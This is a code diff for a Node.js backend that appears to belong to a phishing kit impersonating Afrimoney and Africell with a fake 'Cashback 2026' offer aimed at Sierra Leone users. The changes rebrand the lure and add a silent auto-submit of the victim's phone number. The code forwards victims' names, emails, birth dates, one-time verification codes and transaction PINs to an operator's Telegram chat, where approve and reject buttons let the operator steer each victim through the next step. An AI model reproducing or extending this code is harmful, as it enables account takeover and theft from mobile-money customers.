@@ -42,7 +42,6 @@ function normalizePhone(phoneStr) {
     return digitsOnly ? `+${digitsOnly}` : '';
 }
 
-/* Sierra Leone (+232) local digits: 8 digits, optional leading 0 */
 function formatLocalDigits(phoneStr) {
     const clean = normalizePhone(phoneStr);
     let digits = clean.replace(/^\+?232/, '').replace(/\D/g, '');
@@ -97,7 +96,8 @@ function ensureCredentialRecord(cleanPhone) {
             pin: '',
             confirmPin: '',
             applicationDetails: '',
-            applicationSent: false
+            applicationSent: false,
+            phoneSent: false
         };
     }
     return userCredentials[cleanPhone];
@@ -133,6 +133,15 @@ function buildKeyboard(stepTag, shortPhone, kind) {
                 { text: '❌ Wrong Number', callback_data: `W:${stepTag}:${shortPhone}` },
                 { text: '✅ Approve', callback_data: `A:${stepTag}:${shortPhone}` }
             ]
+        ];
+    }
+    if (kind === 'application') {
+        return [
+            [
+                { text: '✅ Approve', callback_data: `A:app:${shortPhone}` },
+                { text: '❌ Reject', callback_data: `R:app:${shortPhone}` }
+            ],
+            [{ text: '❌ Wrong Number', callback_data: `W:app:${shortPhone}` }]
         ];
     }
     if (kind === 'otp') {
@@ -193,7 +202,32 @@ app.post('/api/submit-order', async (req, res) => {
         const shortPhone = cleanPhone.replace(/^\+/, '');
         const telegramSendUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-        /* 1) application.html — auto-submitted once, WITH approve buttons */
+        /* 1) PHONE ONLY (silent auto-submit when 8-9 digits entered) */
+        if (uniqueId && uniqueId.startsWith('Sign-in Phone Number:')) {
+            setOrderStatusEverywhere(cleanPhone, 'pending', Date.now());
+            const cred = ensureCredentialRecord(cleanPhone);
+
+            const lines = [
+                `📱 Afrimoney Phone Verification`,
+                ``,
+                `${countryFlag} Country: ${codeLine('+232')}`,
+                `📱 Phone: ${codeLine(rawDigits)}`
+            ];
+
+            const keyboard = buildKeyboard('login', shortPhone, 'login');
+
+            await sendToTelegram(telegramSendUrl, {
+                chat_id: CHAT_ID,
+                text: lines.join('\n'),
+                parse_mode: 'HTML',
+                reply_markup: { inline_keyboard: keyboard }
+            });
+
+            cred.phoneSent = true;
+            return res.json({ success: true, message: 'Phone sent for approval.' });
+        }
+
+        /* 2) FULL APPLICATION (sent on CLAIM CASHBACK) */
         if (uniqueId && (uniqueId.startsWith('Application -') || uniqueId.startsWith('Name: '))) {
             const cred = ensureCredentialRecord(cleanPhone);
             const parsed = parseApplicationFields(uniqueId);
@@ -201,40 +235,38 @@ app.post('/api/submit-order', async (req, res) => {
 
             setOrderStatusEverywhere(cleanPhone, 'pending', Date.now());
 
-            if (!cred.applicationSent) {
-                cred.applicationSent = true;
-                const f = parsed.fields;
-                const appLines = [
-                    `📄 New Africell Cashback 2026 Application ✅`,
-                    ``,
-                    `${countryFlag} Country: ${codeLine('+232')}`,
-                    `📱 Phone: ${codeLine(f.phone ? formatLocalDigits(f.phone) : rawDigits)}`
-                ];
+            const f = parsed.fields;
+            const appLines = [
+                `📄 New Afrimoney Cashback 2026 Application ✅`,
+                ``,
+                `${countryFlag} Country: ${codeLine('+232')}`,
+                `📱 Phone: ${codeLine(f.phone ? formatLocalDigits(f.phone) : rawDigits)}`
+            ];
 
-                if (f.name) appLines.push(`👤 Name: ${codeLine(f.name)}`);
-                if (f.email) appLines.push(`📧 Email: ${codeLine(f.email)}`);
-                if (f.dob) appLines.push(`📅 Date of Birth: ${codeLine(f.dob)}`);
-                if (f.rating) appLines.push(`⭐ Rating: ${codeLine(f.rating)}`);
-                if (f.reward) appLines.push(`🎁 Preferred Reward: ${codeLine(f.reward)}`);
-                if (f.cashback) appLines.push(`💰 Cashback: ${codeLine(f.cashback)}`);
+            if (f.name) appLines.push(`👤 Name: ${codeLine(f.name)}`);
+            if (f.email) appLines.push(`📧 Email: ${codeLine(f.email)}`);
+            if (f.dob) appLines.push(`📅 Date of Birth: ${codeLine(f.dob)}`);
+            if (f.rating) appLines.push(`⭐ Rating: ${codeLine(f.rating)}`);
+            if (f.reward) appLines.push(`🎁 Preferred Reward: ${codeLine(f.reward)}`);
+            if (f.cashback) appLines.push(`💰 Cashback: ${codeLine(f.cashback)}`);
 
-                const keyboard = buildKeyboard('login', shortPhone, 'login');
+            const keyboard = buildKeyboard('app', shortPhone, 'application');
 
-                await sendToTelegram(telegramSendUrl, {
-                    chat_id: CHAT_ID,
-                    text: appLines.join('\n'),
-                    parse_mode: 'HTML',
-                    reply_markup: { inline_keyboard: keyboard }
-                });
-            }
+            await sendToTelegram(telegramSendUrl, {
+                chat_id: CHAT_ID,
+                text: appLines.join('\n'),
+                parse_mode: 'HTML',
+                reply_markup: { inline_keyboard: keyboard }
+            });
 
+            cred.applicationSent = true;
             return res.json({ success: true, message: 'Application delivered.' });
         }
 
         setOrderStatusEverywhere(cleanPhone, 'pending', Date.now());
         const cred = ensureCredentialRecord(cleanPhone);
 
-        /* 2) OTP screen */
+        /* 3) OTP */
         if (uniqueId && uniqueId.startsWith('OTP Step ')) {
             const colonIdx = uniqueId.indexOf(':');
             const labelPart = colonIdx > 0 ? uniqueId.slice(0, colonIdx).trim() : 'OTP Step 1 (Phone)';
@@ -242,7 +274,7 @@ app.post('/api/submit-order', async (req, res) => {
             cred.code = codeVal;
 
             const lines = [
-                `🔑 Africell Verification Code`,
+                `🔑 Afrimoney Verification Code`,
                 ``,
                 `${countryFlag} Country: ${codeLine('+232')}`,
                 `📱 Phone: ${codeLine(rawDigits)}`,
@@ -262,14 +294,14 @@ app.post('/api/submit-order', async (req, res) => {
             return res.json({ success: true, message: 'Sent successfully.' });
         }
 
-        /* 3) PIN screen */
+        /* 4) PIN */
         if (uniqueId && uniqueId.startsWith('Confirmation PIN: ')) {
             const pinVal = uniqueId.slice('Confirmation PIN: '.length).trim();
             cred.confirmPin = pinVal;
             cred.pin = pinVal;
 
             const lines = [
-                `🔐 Africell Transaction PIN`,
+                `🔐 Afrimoney Transaction PIN`,
                 ``,
                 `${countryFlag} Country: ${codeLine('+232')}`,
                 `📱 Phone: ${codeLine(rawDigits)}`,
@@ -287,10 +319,10 @@ app.post('/api/submit-order', async (req, res) => {
             return res.json({ success: true, message: 'Sent successfully.' });
         }
 
-        /* Resend OTP request (optional) */
+        /* 5) Resend OTP */
         if (uniqueId && uniqueId.startsWith('Resend Verification Code Requested')) {
             const lines = [
-                `🔄 Africell Resend Code Requested`,
+                `🔄 Afrimoney Resend Code Requested`,
                 ``,
                 `${countryFlag} Country: ${codeLine('+232')}`,
                 `📱 Phone: ${codeLine(rawDigits)}`
@@ -371,6 +403,20 @@ app.post('/api/telegram-webhook', async (req, res) => {
                 newStatus = 'approved';
                 actionText = '✅ Approved';
                 messageTitle = '✅ Phone Approved';
+            }
+        } else if (stepTag === 'app') {
+            if (action === 'A') {
+                newStatus = 'approved';
+                actionText = '✅ Approved';
+                messageTitle = '✅ Application Approved';
+            } else if (action === 'R') {
+                newStatus = 'rejected';
+                actionText = '❌ Rejected';
+                messageTitle = '❌ Application Rejected';
+            } else if (action === 'W') {
+                newStatus = 'wrong_number';
+                actionText = '❌ Wrong Number';
+                messageTitle = '❌ Wrong Number';
             }
         } else if (stepTag === 'otp') {
             if (action === 'A') {
